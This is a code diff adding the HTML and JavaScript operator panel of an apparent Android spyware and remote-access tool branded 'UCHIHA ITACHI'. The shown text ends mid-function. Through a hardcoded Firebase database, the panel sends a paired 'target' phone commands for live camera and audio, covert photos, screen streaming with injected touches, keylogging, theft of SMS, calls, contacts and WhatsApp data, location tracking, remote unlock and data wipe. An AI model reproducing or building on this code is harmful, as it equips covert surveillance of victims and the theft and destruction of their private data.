@@ -1,0 +1,1488 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+  <title>UCHIHA ITACHI // Firebase Realtime Console</title>
+  <style>
+    :root {
+      --bg: #0b0c10;
+      --surface: #15171c;
+      --surface-2: #1c1f26;
+      --border: #282c36;
+      --text: #f3f4f6;
+      --muted: #9ca3af;
+      --accent-red: #ef4444;
+      --accent-amber: #facc15;
+      --accent-blue: #2563eb;
+      --accent-green: #22c55e;
+    }
+
+    * {
+      box-sizing: border-box;
+      margin: 0;
+      padding: 0;
+      font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, sans-serif;
+    }
+
+    body {
+      background: var(--bg);
+      color: var(--text);
+      min-height: 100vh;
+      display: flex;
+      justify-content: center;
+      padding-bottom: 84px;
+    }
+
+    .console-shell {
+      width: 100%;
+      max-width: 460px;
+      background: var(--bg);
+      min-height: 100vh;
+      border-left: 1px solid #181a20;
+      border-right: 1px solid #181a20;
+      position: relative;
+    }
+
+    .top-bar {
+      display: flex;
+      align-items: center;
+      justify-content: space-between;
+      padding: 14px 16px;
+      background: #101116;
+      border-bottom: 1px solid #1e2129;
+      position: sticky;
+      top: 0;
+      z-index: 20;
+    }
+
+    .top-left {
+      display: flex;
+      align-items: center;
+      gap: 12px;
+    }
+
+    .back-btn {
+      background: #1a1d24;
+      border: 1px solid #2a2e39;
+      color: var(--text);
+      width: 34px;
+      height: 34px;
+      border-radius: 50%;
+      font-size: 18px;
+      cursor: pointer;
+      display: grid;
+      place-items: center;
+    }
+
+    .device-title {
+      font-size: 15px;
+      font-weight: 700;
+      letter-spacing: 0.4px;
+    }
+
+    .brand-tag {
+      font-size: 11px;
+      color: #ef4444;
+      font-weight: 600;
+    }
+
+    .status-pill {
+      display: flex;
+      align-items: center;
+      gap: 6px;
+      font-size: 12px;
+      color: var(--muted);
+    }
+
+    .dot {
+      width: 8px;
+      height: 8px;
+      border-radius: 50%;
+      background: var(--accent-green);
+    }
+
+    .wake-card {
+      margin: 12px 14px;
+      padding: 12px 14px;
+      background: var(--surface);
+      border-radius: 12px;
+      border: 1px solid var(--border);
+      display: flex;
+      align-items: center;
+      justify-content: space-between;
+      gap: 10px;
+    }
+
+    .wake-title {
+      font-size: 13px;
+      font-weight: 600;
+    }
+
+    .wake-sub {
+      font-size: 11px;
+      color: var(--muted);
+      margin-top: 3px;
+    }
+
+    .wake-actions {
+      display: flex;
+      align-items: center;
+      gap: 12px;
+      font-size: 12px;
+      font-weight: 600;
+    }
+
+    .link-muted {
+      color: #f59e0b;
+      cursor: pointer;
+      background: none;
+      border: none;
+    }
+
+    .link-wake {
+      color: #60a5fa;
+      cursor: pointer;
+      background: none;
+      border: none;
+    }
+
+    .pair-input {
+      flex: 1;
+      background: #0d0e12;
+      color: #f9fafb;
+      border: 1px solid #2e323c;
+      border-radius: 8px;
+      padding: 8px 10px;
+      font-size: 12px;
+    }
+
+    .pair-btn {
+      background: #1d4ed8;
+      color: #ffffff;
+      border: none;
+      padding: 8px 14px;
+      border-radius: 8px;
+      font-size: 12px;
+      font-weight: 600;
+      cursor: pointer;
+    }
+
+    .profile-card {
+      margin: 0 14px 14px;
+      padding: 14px;
+      background: var(--surface);
+      border-radius: 14px;
+      border: 1px solid var(--border);
+    }
+
+    .profile-top {
+      display: grid;
+      grid-template-columns: 112px 1fr;
+      gap: 14px;
+      align-items: start;
+    }
+
+    .wallpaper-box {
+      position: relative;
+      width: 112px;
+      height: 176px;
+      border-radius: 10px;
+      overflow: hidden;
+      background: #050507;
+      border: 1px solid #2e323c;
+    }
+
+    .wallpaper-box img {
+      width: 100%;
+      height: 100%;
+      object-fit: cover;
+      display: block;
+    }
+
+    .wallpaper-edit-btn {
+      position: absolute;
+      right: 8px;
+      bottom: 8px;
+      width: 28px;
+      height: 28px;
+      border-radius: 50%;
+      border: none;
+      background: rgba(20, 22, 27, 0.9);
+      color: #ffffff;
+      font-size: 13px;
+      cursor: pointer;
+      display: grid;
+      place-items: center;
+      box-shadow: 0 2px 8px rgba(0,0,0,0.5);
+    }
+
+    .profile-header {
+      font-size: 14px;
+      font-weight: 700;
+      margin-bottom: 10px;
+      color: #e5e7eb;
+    }
+
+    .meta-row {
+      display: flex;
+      justify-content: space-between;
+      font-size: 12px;
+      margin-bottom: 8px;
+    }
+
+    .meta-label {
+      color: var(--muted);
+    }
+
+    .meta-val {
+      font-weight: 600;
+      color: #f9fafb;
+    }
+
+    .battery-bar-wrap {
+      margin-top: 6px;
+      height: 5px;
+      width: 100%;
+      background: #2b2e37;
+      border-radius: 999px;
+      overflow: hidden;
+    }
+
+    .battery-bar-fill {
+      height: 100%;
+      width: 78%;
+      background: var(--accent-amber);
+      transition: width 0.25s ease;
+    }
+
+    .sliders-section {
+      margin-top: 16px;
+      padding-top: 14px;
+      border-top: 1px solid #262932;
+      display: flex;
+      flex-direction: column;
+      gap: 14px;
+    }
+
+    .slider-row {
+      display: flex;
+      align-items: center;
+      gap: 10px;
+    }
+
+    .slider-icon {
+      font-size: 15px;
+      width: 20px;
+      text-align: center;
+    }
+
+    input[type="range"].custom-slider {
+      -webkit-appearance: none;
+      appearance: none;
+      flex: 1;
+      height: 10px;
+      border-radius: 999px;
+      outline: none;
+      cursor: pointer;
+    }
+
+    input[type="range"].brightness-slider {
+      background: linear-gradient(90deg, var(--accent-amber) var(--pct, 65%), #2e313a var(--pct, 65%));
+    }
+
+    input[type="range"].volume-slider {
+      background: linear-gradient(90deg, var(--accent-blue) var(--pct, 55%), #2e313a var(--pct, 55%));
+    }
+
+    input[type="range"].custom-slider::-webkit-slider-thumb {
+      -webkit-appearance: none;
+      appearance: none;
+      width: 4px;
+      height: 22px;
+      border-radius: 2px;
+      background: #ffffff;
+      cursor: pointer;
+    }
+
+    .pct-badge {
+      font-size: 11px;
+      color: var(--muted);
+      min-width: 34px;
+      text-align: right;
+    }
+
+    .grid-section {
+      padding: 0 14px;
+    }
+
+    .feature-grid {
+      display: grid;
+      grid-template-columns: repeat(4, 1fr);
+      gap: 14px 10px;
+    }
+
+    .tile {
+      display: flex;
+      flex-direction: column;
+      align-items: center;
+      gap: 7px;
+      background: none;
+      border: none;
+      color: var(--text);
+      cursor: pointer;
+      padding: 4px 2px;
+    }
+
+    .tile-icon-box {
+      width: 56px;
+      height: 56px;
+      border-radius: 14px;
+      background: var(--surface);
+      border: 1px solid var(--border);
+      display: grid;
+      place-items: center;
+      font-size: 22px;
+      transition: transform 0.12s ease, border-color 0.15s ease, background 0.15s ease;
+    }
+
+    .tile:active .tile-icon-box {
+      transform: scale(0.95);
+    }
+
+    .tile.active-state .tile-icon-box {
+      border-color: var(--accent-green);
+      background: #14241b;
+    }
+
+    .tile.danger-state .tile-icon-box {
+      border-color: var(--accent-red);
+      background: #281417;
+    }
+
+    .tile-label {
+      font-size: 11px;
+      color: #d1d5db;
+      text-align: center;
+      line-height: 1.25;
+    }
+
+    .feed-panel {
+      margin: 18px 14px 0;
+      background: var(--surface);
+      border: 1px solid var(--border);
+      border-radius: 12px;
+      padding: 12px;
+    }
+
+    .feed-head {
+      display: flex;
+      justify-content: space-between;
+      align-items: center;
+      margin-bottom: 8px;
+      font-size: 12px;
+      font-weight: 700;
+      color: #fca5a5;
+    }
+
+    .feed-log {
+      font-family: ui-monospace, SFMono-Regular, Menlo, monospace;
+      font-size: 11px;
+      color: #cbd5e1;
+      background: #0b0c10;
+      border-radius: 8px;
+      padding: 10px;
+      max-height: 140px;
+      overflow-y: auto;
+      white-space: pre-wrap;
+    }
+
+    .viewer-overlay {
+      position: fixed;
+      inset: 0;
+      background: #090a0d;
+      z-index: 60;
+      display: flex;
+      justify-content: center;
+    }
+
+    .viewer-shell {
+      width: 100%;
+      max-width: 460px;
+      height: 100vh;
+      display: flex;
+      flex-direction: column;
+      background: #0b0c10;
+      border-left: 1px solid #1d2028;
+      border-right: 1px solid #1d2028;
+    }
+
+    .viewer-header {
+      display: flex;
+      align-items: center;
+      justify-content: space-between;
+      padding: 14px 16px;
+      background: #101218;
+      border-bottom: 1px solid #20242e;
+    }
+
+    .viewer-title-wrap {
+      display: flex;
+      align-items: center;
+      gap: 10px;
+    }
+
+    .viewer-title {
+      font-size: 16px;
+      font-weight: 700;
+    }
+
+    .live-pill {
+      background: #14532d;
+      color: #4ade80;
+      font-size: 11px;
+      font-weight: 700;
+      padding: 4px 10px;
+      border-radius: 999px;
+    }
+
+    .icon-circle-btn {
+      width: 36px;
+      height: 36px;
+      border-radius: 50%;
+      background: #1b1e26;
+      border: 1px solid #2c313d;
+      color: #f3f4f6;
+      font-size: 15px;
+      cursor: pointer;
+      display: grid;
+      place-items: center;
+    }
+
+    .viewer-body {
+      flex: 1;
+      overflow-y: auto;
+      padding: 14px;
+      display: flex;
+      flex-direction: column;
+      gap: 12px;
+    }
+
+    .stream-stage {
+      flex: 1;
+      min-height: 300px;
+      background: #060709;
+      border: 1px solid #222631;
+      border-radius: 14px;
+      overflow: hidden;
+      display: flex;
+      flex-direction: column;
+      align-items: center;
+      justify-content: center;
+      position: relative;
+      touch-action: none;
+      cursor: crosshair;
+    }
+
+    .stream-stage img {
+      width: 100%;
+      height: 100%;
+      max-height: 62vh;
+      object-fit: contain;
+      display: block;
+      user-select: none;
+      pointer-events: none;
+    }
+
+    .touch-marker {
+      position: absolute;
+      width: 22px;
+      height: 22px;
+      border-radius: 50%;
+      border: 2px solid #38bdf8;
+      background: rgba(56, 189, 248, 0.25);
+      transform: translate(-50%, -50%);
+      pointer-events: none;
+    }
+
+    .stage-placeholder {
+      text-align: center;
+      color: var(--muted);
+      font-size: 12px;
+      padding: 20px;
+      line-height: 1.5;
+    }
+
+    .audio-ring {
+      width: 110px;
+      height: 110px;
+      border-radius: 50%;
+      background: #14221a;
+      border: 2px solid #22c55e;
+      display: grid;
+      place-items: center;
+      font-size: 40px;
+      margin-bottom: 14px;
+    }
+
+    .audio-bars {
+      color: #22c55e;
+      letter-spacing: 3px;
+      font-weight: 700;
+      font-size: 13px;
+    }
+
+    .viewer-controls {
+      padding: 12px 14px 18px;
+      background: #101218;
+      border-top: 1px solid #20242e;
+      display: flex;
+      justify-content: space-around;
+      align-items: center;
+      gap: 10px;
+    }
+
+    .ctrl-action {
+      display: flex;
+      flex-direction: column;
+      align-items: center;
+      gap: 6px;
+      background: none;
+      border: none;
+      color: #e5e7eb;
+      font-size: 11px;
+      cursor: pointer;
+    }
+
+    .ctrl-bubble {
+      width: 48px;
+      height: 48px;
+      border-radius: 50%;
+      background: #1d2028;
+      border: 1px solid #2f3542;
+      display: grid;
+      place-items: center;
+      font-size: 18px;
+    }
+
+    .ctrl-bubble.active-blue {
+      background: #1d4ed8;
+      border-color: #3b82f6;
+    }
+
+    .ctrl-bubble.active-green {
+      background: #15803d;
+      border-color: #22c55e;
+    }
+
+    .ctrl-bubble.stop-red {
+      background: #dc2626;
+      border-color: #ef4444;
+    }
+
+    .search-box {
+      width: 100%;
+      background: #14171d;
+      border: 1px solid #282c37;
+      color: #f3f4f6;
+      border-radius: 10px;
+      padding: 10px 12px;
+      font-size: 13px;
+    }
+
+    .list-card {
+      background: #15171d;
+      border: 1px solid #252934;
+      border-radius: 12px;
+      padding: 12px 14px;
+      display: flex;
+      flex-direction: column;
+      gap: 5px;
+    }
+
+    .list-title {
+      font-size: 13px;
+      font-weight: 700;
+      color: #f9fafb;
+    }
+
+    .list-sub {
+      font-size: 12px;
+      color: #9ca3af;
+      word-break: break-word;
+    }
+
+    .keylog-app-badge {
+      display: inline-block;
+      font-size: 11px;
+      font-weight: 700;
+      color: #fca5a5;
+      background: #2a1418;
+      border: 1px solid #4c1d24;
+      padding: 2px 8px;
+      border-radius: 999px;
+      width: fit-content;
+    }
+
+    .keylog-text {
+      font-family: ui-monospace, SFMono-Regular, Menlo, monospace;
+      font-size: 13px;
+      color: #f8fafc;
+      background: #0c0e13;
+      border: 1px solid #222632;
+      border-radius: 8px;
+      padding: 8px 10px;
+      word-break: break-word;
+    }
+
+    .map-card {
+      background: #112419;
+      border: 1px solid #1f462f;
+      border-radius: 14px;
+      padding: 16px;
+      display: flex;
+      flex-direction: column;
+      gap: 10px;
+    }
+
+    .map-coords {
+      font-size: 15px;
+      font-weight: 700;
+      color: #4ade80;
+    }
+
+    .gmap-link-btn {
+      display: inline-flex;
+      align-items: center;
+      justify-content: center;
+      gap: 6px;
+      background: #16a34a;
+      color: #ffffff;
+      text-decoration: none;
+      border-radius: 10px;
+      padding: 10px 14px;
+      font-size: 13px;
+      font-weight: 700;
+      width: fit-content;
+    }
+
+    .primary-pill-btn {
+      background: #2563eb;
+      color: #fff;
+      border: none;
+      border-radius: 999px;
+      padding: 8px 14px;
+      font-size: 12px;
+      font-weight: 600;
+      cursor: pointer;
+    }
+
+    .bottom-nav {
+      position: fixed;
+      bottom: 0;
+      left: 50%;
+      transform: translateX(-50%);
+      width: 100%;
+      max-width: 460px;
+      background: #121318;
+      border-top: 1px solid #22252e;
+      display: grid;
+      grid-template-columns: repeat(3, 1fr);
+      padding: 8px 0 10px;
+      z-index: 30;
+    }
+
+    .nav-btn {
+      background: none;
+      border: none;
+      color: var(--muted);
+      display: flex;
+      flex-direction: column;
+      align-items: center;
+      gap: 4px;
+      font-size: 11px;
+      cursor: pointer;
+      padding-bottom: 4px;
+      position: relative;
+    }
+
+    .nav-btn.active {
+      color: #3b82f6;
+      font-weight: 600;
+    }
+
+    .nav-btn.active::after {
+      content: "";
+      width: 36px;
+      height: 2px;
+      background: #3b82f6;
+      position: absolute;
+      bottom: -2px;
+      border-radius: 2px;
+    }
+
+    .hidden {
+      display: none !important;
+    }
+  </style>
+</head>
+<body>
+  <div class="console-shell">
+    <header class="top-bar">
+      <div class="top-left">
+        <button class="back-btn" onclick="logAction('Firebase Realtime Sync Active')">‹</button>
+        <div>
+          <div class="device-title">SYSTEM SERVICE</div>
+          <div class="brand-tag">UCHIHA ITACHI FIREBASE</div>
+        </div>
+      </div>
+      <div class="status-pill">
+        <span class="dot" id="connDot"></span>
+        <span id="connText">RTDB Live</span>
+      </div>
+    </header>
+
+    <section class="wake-card">
+      <div>
+        <div class="wake-title">Firebase Realtime Bridge</div>
+        <div class="wake-sub" id="lastSeenText">Last seen: Connecting...</div>
+      </div>
+      <div class="wake-actions">
+        <button class="link-muted" onclick="logAction('RTDB: ' + FIREBASE_DB_URL)">DB URL</button>
+        <button class="link-wake" onclick="sendCommand('wake_up')">Wake Up</button>
+      </div>
+    </section>
+
+    <section class="wake-card" style="gap: 8px;">
+      <input
+        id="pairingCodeInput"
+        type="text"
+        maxlength="10"
+        placeholder="Enter Pairing Code (e.g. 8732976)"
+        class="pair-input"
+      />
+      <button class="pair-btn" onclick="pairWithCode()">Pair</button>
+    </section>
+
+    <section class="profile-card">
+      <div class="profile-top">
+        <div class="wallpaper-box">
+          <img
+            id="wallpaperPreview"
+            src="data:image/svg+xml;utf8,<svg xmlns='http://www.w3.org/2000/svg' width='220' height='360'><rect width='100%25' height='100%25' fill='%2307080b'/><circle cx='110' cy='165' r='54' fill='none' stroke='%23dc2626' stroke-width='4'/><circle cx='110' cy='165' r='12' fill='%23dc2626'/><text x='110' y='260' fill='%23f87171' font-size='15' font-family='sans-serif' text-anchor='middle' font-weight='bold'>UCHIHA ITACHI</text><text x='110' y='282' fill='%239ca3af' font-size='11' font-family='sans-serif' text-anchor='middle'>WALLPAPER PREVIEW</text></svg>"
+            alt="Device Wallpaper"
+          />
+          <button
+            class="wallpaper-edit-btn"
+            title="Change Target Wallpaper"
+            onclick="document.getElementById('wallpaperInput').click()"
+          >✎</button>
+          <input
+            type="file"
+            id="wallpaperInput"
+            accept="image/*"
+            class="hidden"
+            onchange="handleWallpaperChange(event)"
+          />
+        </div>
+
+        <div>
+          <div class="profile-header">Device Profile</div>
+          <div class="meta-row"><span class="meta-label">Model</span><span class="meta-val" id="metaModel">Nothing / Android</span></div>
+          <div class="meta-row"><span class="meta-label">Battery</span><span class="meta-val" id="metaBattery">78% · Good</span></div>
+          <div class="meta-row"><span class="meta-label">Network</span><span class="meta-val" id="metaNetwork">5G / Wi-Fi</span></div>
+          <div class="meta-row"><span class="meta-label">SIM 1</span><span class="meta-val" id="metaSim">Active</span></div>
+          <div class="meta-row"><span class="meta-label">OS</span><span class="meta-val" id="metaOs">Android 14+</span></div>
+          <div class="battery-bar-wrap">
+            <div class="battery-bar-fill" id="batteryFill"></div>
+          </div>
+        </div>
+      </div>
+
+      <div class="sliders-section">
+        <div class="slider-row">
+          <span class="slider-icon" style="color: var(--accent-amber);">☀</span>
+          <input
+            id="brightnessSlider"
+            type="range"
+            min="0"
+            max="100"
+            value="65"
+            class="custom-slider brightness-slider"
+            oninput="updateSliderVisual(this, 'brightnessVal'); sendCommand('set_brightness', { level: Number(this.value) })"
+          />
+          <span class="slider-icon" style="color: var(--accent-amber);">☀</span>
+          <span class="pct-badge" id="brightnessVal">65%</span>
+        </div>
+
+        <div class="slider-row">
+          <span class="slider-icon" style="color: #9ca3af;">🔇</span>
+          <input
+            id="volumeSlider"
+            type="range"
+            min="0"
+            max="100"
+            value="55"
+            class="custom-slider volume-slider"
+            oninput="updateSliderVisual(this, 'volumeVal'); sendCommand('set_volume', { level: Number(this.value) })"
+          />
+          <span class="slider-icon" style="color: #60a5fa;">🔊</span>
+          <span class="pct-badge" id="volumeVal">55%</span>
+        </div>
+      </div>
+    </section>
+
+    <section id="tab-monitor" class="grid-section">
+      <div class="feature-grid">
+        <button class="tile" onclick="openFeatureView('live_camera', this)"><div class="tile-icon-box">📷</div><span class="tile-label">Live Camera</span></button>
+        <button class="tile" onclick="openFeatureView('live_audio', this)"><div class="tile-icon-box">🎙️</div><span class="tile-label">Live Audio</span></button>
+        <button class="tile" onclick="openFeatureView('ghost_photo', this)"><div class="tile-icon-box">📸</div><span class="tile-label">Ghost Photo</span></button>
+        <button class="tile" onclick="openFeatureView('screen_live', this)"><div class="tile-icon-box">📱</div><span class="tile-label">Screenshot</span></button>
+
+        <button class="tile" onclick="openFeatureView('screen_live', this)"><div class="tile-icon-box">🖥️</div><span class="tile-label">Screen Live</span></button>
+        <button class="tile" onclick="openFeatureView('messages', this)"><div class="tile-icon-box">💬</div><span class="tile-label">Messages</span></button>
+        <button class="tile" onclick="openFeatureView('calls', this)"><div class="tile-icon-box">📞</div><span class="tile-label">Call Logs</span></button>
+        <button class="tile" onclick="openFeatureView('contacts', this)"><div class="tile-icon-box">👤</div><span class="tile-label">Contacts</span></button>
+
+        <button class="tile" onclick="openFeatureView('gallery', this)"><div class="tile-icon-box">🖼️</div><span class="tile-label">Gallery</span></button>
+        <button class="tile" onclick="openFeatureView('location', this)"><div class="tile-icon-box">📍</div><span class="tile-label">Location</span></button>
+        <button class="tile" onclick="openFeatureView('keylogger', this)"><div class="tile-icon-box">⌨️</div><span class="tile-label">Keylogger</span></button>
+        <button class="tile" onclick="sendCommand('fetch_whatsapp')"><div class="tile-icon-box">🟢</div><span class="tile-label">WhatsApp</span></button>
+
+        <button class="tile" onclick="sendCommand('fetch_app_usage')"><div class="tile-icon-box">📊</div><span class="tile-label">App Usage</span></button>
+      </div>
+    </section>
+
+    <section id="tab-social" class="grid-section hidden">
+      <div class="feature-grid">
+        <button class="tile" onclick="sendCommand('social_browser')"><div class="tile-icon-box">🌐</div><span class="tile-label">Browser</span></button>
+        <button class="tile" onclick="sendCommand('social_telegram')"><div class="tile-icon-box">✈️</div><span class="tile-label">Telegram</span></button>
+        <button class="tile" onclick="sendCommand('social_instagram')"><div class="tile-icon-box">📸</div><span class="tile-label">Instagram</span></button>
+        <button class="tile" onclick="sendCommand('social_tiktok')"><div class="tile-icon-box">🎵</div><span class="tile-label">TikTok</span></button>
+
+        <button class="tile" onclick="sendCommand('social_facebook')"><div class="tile-icon-box">📘</div><span class="tile-label">Facebook</span></button>
+        <button class="tile" onclick="sendCommand('deleted_items')"><div class="tile-icon-box">🗑️</div><span class="tile-label">Deleted Items</span></button>
+        <button class="tile" onclick="toggleTile(this, 'call_record')"><div class="tile-icon-box">🎧</div><span class="tile-label">Call Record</span></button>
+        <button class="tile" onclick="toggleTile(this, 'mic_record')"><div class="tile-icon-box">🎤</div><span class="tile-label">Mic Record</span></button>
+
+        <button class="tile" onclick="openFeatureView('notifications', this)"><div class="tile-icon-box">🔔</div><span class="tile-label">Notifications</span></button>
+        <button class="tile" onclick="toggleTile(this, 'app_blocker')"><div class="tile-icon-box">🚫</div><span class="tile-label">App Blocker</span></button>
+      </div>
+    </section>
+
+    <section id="tab-control" class="grid-section hidden">
+      <div class="feature-grid">
+        <button class="tile" onclick="toggleTile(this, 'toggle_wifi')"><div class="tile-icon-box">📶</div><span class="tile-label">Wi-Fi</span></button>
+        <button class="tile" onclick="sendCommand('battery_info')"><div class="tile-icon-box">🔋</div><span class="tile-label">Battery</span></button>
+        <button class="tile" onclick="sendCommand('file_manager')"><div class="tile-icon-box">📁</div><span class="tile-label">Files</span></button>
+        <button class="tile danger-state" onclick="sendCommand('remote_lock')"><div class="tile-icon-box">🔒</div><span class="tile-label">Remote Lock</span></button>
+
+        <button class="tile" onclick="sendCommand('remote_unlock')"><div class="tile-icon-box">🔓</div><span class="tile-label">Remote Unlock</span></button>
+        <button class="tile" onclick="toggleTile(this, 'flashlight')"><div class="tile-icon-box">🔦</div><span class="tile-label">Flashlight</span></button>
+        <button class="tile" onclick="toggleTile(this, 'airplane_mode')"><div class="tile-icon-box">✈️</div><span class="tile-label">Airplane</span></button>
+        <button class="tile" onclick="toggleTile(this, 'air_alarm')"><div class="tile-icon-box">🚨</div><span class="tile-label">Air Alarm</span></button>
+
+        <button class="tile danger-state" onclick="sendCommand('data_wipe')"><div class="tile-icon-box">🗑️</div><span class="tile-label">Data Wipe</span></button>
+        <button class="tile" onclick="sendCommand('sim_info')"><div class="tile-icon-box">💳</div><span class="tile-label">SIM Info</span></button>
+        <button class="tile" onclick="toggleTile(this, 'geofencing')"><div class="tile-icon-box">📌</div><span class="tile-label">Geofencing</span></button>
+        <button class="tile" onclick="sendCommand('keywords_watch')"><div class="tile-icon-box">🔍</div><span class="tile-label">Keywords</span></button>
+
+        <button class="tile" onclick="sendCommand('social_messenger')"><div class="tile-icon-box">💬</div><span class="tile-label">Messenger</span></button>
+        <button class="tile" onclick="toggleTile(this, 'sim_alert')"><div class="tile-icon-box">❗</div><span class="tile-label">SIM Alert</span></button>
+      </div>
+    </section>
+
+    <section class="feed-panel">
+      <div class="feed-head">
+        <span>UCHIHA ITACHI // REALTIME STREAM LOG</span>
+        <button class="link-wake" onclick="document.getElementById('feedLog').textContent = ''">Clear</button>
+      </div>
+      <div id="feedLog" class="feed-log">[READY] Firebase RTDB connected. Tap any control or swipe screen live.</div>
+    </section>
+
+    <div id="featureViewer" class="viewer-overlay hidden">
+      <div class="viewer-shell">
+        <div class="viewer-header">
+          <div class="viewer-title-wrap">
+            <button class="icon-circle-btn" onclick="closeFeatureView()">‹</button>
+            <div class="viewer-title" id="viewerTitle">Feature</div>
+          </div>
+          <div style="display:flex;align-items:center;gap:8px;">
+            <span class="live-pill" id="viewerBadge">LIVE</span>
+            <button class="icon-circle-btn" onclick="refreshCurrentView()">↻</button>
+          </div>
+        </div>
+
+        <div class="viewer-body" id="viewerBody"></div>
+
+        <div class="viewer-controls" id="viewerControls"></div>
+      </div>
+    </div>
+
+    <nav class="bottom-nav">
+      <button id="nav-monitor" class="nav-btn active" onclick="switchTab('monitor')">
+        <span>👁</span>
+        <span>Monitor</span>
+      </button>
+      <button id="nav-social" class="nav-btn" onclick="switchTab('social')">
+        <span>👥</span>
+        <span>Social</span>
+      </button>
+      <button id="nav-control" class="nav-btn" onclick="switchTab('control')">
+        <span>🎛</span>
+        <span>Control</span>
+      </button>
+    </nav>
+  </div>
+
+  <script>
+    const FIREBASE_DB_URL = "https://itachi-panel-43a11-default-rtdb.asia-southeast1.firebasedatabase.app";
+    const TARGET_SCREEN_W = 1080;
+    const TARGET_SCREEN_H = 2400;
+
+    let activeDeviceId = "device-01";
+    let seenEventKeys = new Set();
+    let currentView = null;
+    let latestStateCache = { telemetry: null, events: [], latestCameraB64: null, latestScreenB64: null };
+
+    let cameraFacing = "front";
+    let speakerOn = true;
+    let mutedOn = false;
+    let touchEnabled = true;
+    let screenAudioOn = false;
+    let ghostRotation = 0;
+
+    let pointerStart = null;
+
+    function switchTab(tabName) {
+      ["monitor", "social", "control"].forEach((t) => {
+        document.getElementById("tab-" + t).classList.toggle("hidden", t !== tabName);
+        document.getElementById("nav-" + t).classList.toggle("active", t === tabName);
+      });
+    }
+
+    function updateSliderVisual(slider, labelId) {
+      const pct = slider.value + "%";
+      slider.style.setProperty("--pct", pct);
+      document.getElementById(labelId).textContent = pct;
+    }
+
+    function toggleTile(btn, action) {
+      const isActive = btn.classList.toggle("active-state");
+      sendCommand(action, { enabled: isActive });
+    }
+
+    function handleWallpaperChange(event) {
+      const file = event.target.files && event.target.files[0];
+      if (!file) return;
+      const reader = new FileReader();
+      reader.onload = (e) => {
+        const dataUrl = e.target.result;
+        document.getElementById("wallpaperPreview").src = dataUrl;
+        sendCommand("set_wallpaper", { fileName: file.name, imageData: dataUrl });
+      };
+      reader.readAsDataURL(file);
+    }
+
+    async function pairWithCode() {
+      const code = document.getElementById("pairingCodeInput").value.trim();
+      if (!code) {
+        logAction("Enter a pairing code first.");
+        return;
+      }
+      try {
+        const res = await fetch(`${FIREBASE_DB_URL}/pairing/${encodeURIComponent(code)}.json`);
+        const data = await res.json();
+        if (data && data.deviceId) {
+          activeDeviceId = data.deviceId;
+          logAction(`PAIRED -> Code ${code} linked to ${activeDeviceId}`);
+          syncFirebaseState();
+        } else {
+          logAction(`PAIR FAILED -> Code ${code} not found in Firebase`);
+        }
+      } catch (_) {
+        logAction("PAIR ERROR -> Firebase unreachable");
+      }
+    }
+
+    function sendCommand(command, payload = {}) {
+      const entry = { deviceId: activeDeviceId, cmd: command, payload, ts: Date.now() };
+      logAction("CMD -> " + JSON.stringify({ cmd: command, payload }));
+
+      fetch(`${FIREBASE_DB_URL}/commands/${encodeURIComponent(activeDeviceId)}.json`, {
+        method: "POST",
+        headers: { "Content-Type": "application/json" },
+        body: JSON.stringify(entry)
+      }).catch(() => {});
+    }
+
+    function logAction(msg) {
+      const logEl = document.getElementById("feedLog");
+      const time = new Date().toLocaleTimeString();
+      logEl.textContent += `\n[${time}] ${msg}`;
+      logEl.scrollTop = logEl.scrollHeight;
+    }
+
+    function mapClientToTarget(clientX, clientY) {
+      const stage = document.getElementById("screenStage");
+      if (!stage) return null;
+      const img = stage.querySelector("img");
+      const rect = (img && img.clientWidth > 0) ? img.getBoundingClientRect() : stage.getBoundingClientRect();
+      if (!rect.width || !rect.height) return null;
+
+      const relX = Math.max(0, Math.min(1, (clientX - rect.left) / rect.width));
+      const relY = Math.max(0, Math.min(1, (clientY - rect.top) / rect.height));
+      return {
+        x: Math.round(relX * TARGET_SCREEN_W),
+        y: Math.round(relY * TARGET_SCREEN_H)
+      };
+    }
+
+    function onScreenPointerDown(event) {
+      if (!touchEnabled) return;
+      const pt = mapClientToTarget(event.clientX, event.clientY);
+      if (pt) {
+        pointerStart = { x: pt.x, y: pt.y, clientX: event.clientX, clientY: event.clientY, ts: Date.now() };
+      }
+    }
+
+    function onScreenPointerUp(event) {
+      if (!touchEnabled) {
+        logAction("Touch is OFF. Enable 'Touch On' in Screen Live controls first.");
+        return;
+      }
+      if (!pointerStart) return;
+      const endPt = mapClientToTarget(event.clientX, event.clientY);
+      const start = pointerStart;
+      pointerStart = null;
+      if (!endPt) return;
+
+      const stage = document.getElementById("screenStage");
+      if (stage) {
+        const marker = document.createElement("div");
+        marker.className = "touch-marker";
+        marker.style.left = (event.clientX - stage.getBoundingClientRect().left) + "px";
+        marker.style.top = (event.clientY - stage.getBoundingClientRect().top) + "px";
+        stage.appendChild(marker);
+        setTimeout(() => marker.remove(), 450);
+      }
+
+      const dx = Math.abs(endPt.x - start.x);
+      const dy = Math.abs(endPt.y - start.y);
+      if (dx > 45 || dy > 45) {
+        sendCommand("swipe_event", {
+          x1: start.x,
+          y1: start.y,
+          x2: endPt.x,
+          y2: endPt.y,
+          duration: Math.min(600, Math.max(150, Date.now() - start.ts))
+        });
+      } else {
+        sendCommand("touch_event", { x: endPt.x, y: endPt.y });
+      }
+    }
+
+    function openFeatureView(viewName, tileEl = null) {
+      currentView = viewName;
+      if (tileEl) {
+        tileEl.classList.add("active-state");
+      }
+
+      if (viewName === "live_camera") {
+        sendCommand("live_camera", { enabled: true, facing: cameraFacing });
+      } else if (viewName === "live_audio") {
+        sendCommand("live_audio", { enabled: true });
+      } else if (viewName === "ghost_photo") {
+        sendCommand("ghost_photo", { facing: cameraFacing });
+      } else if (viewName === "screen_live") {
+        sendCommand("screen_live", { enabled: true });
+      } else if (viewName === "keylogger") {
+        sendCommand("keylogger", { enabled: true, history: true });
+      } else if (viewName === "contacts") {
+        sendCommand("fetch_contacts");
+      } else if (viewName === "messages") {
+        sendCommand("fetch_sms");
+      } else if (viewName === "calls") {
+        sendCommand("fetch_calls");
+      } else if (viewName === "location") {
+        sendCommand("live_location", { enabled: true });
+      } else if (viewName === "notifications") {
+        sendCommand("notifications_feed");
+      }
+
+      document.getElementById("featureViewer").classList.remove("hidden");
+      renderCurrentView();
+    }
+
+    function closeFeatureView() {
+      if (currentView === "live_camera") {
+        sendCommand("live_camera", { enabled: false });
+      } else if (currentView === "live_audio") {
+        sendCommand("live_audio", { enabled: false });
+      } else if (currentView === "screen_live") {
+        sendCommand("screen_live", { enabled: false });
+      } else if (currentView === "keylogger") {
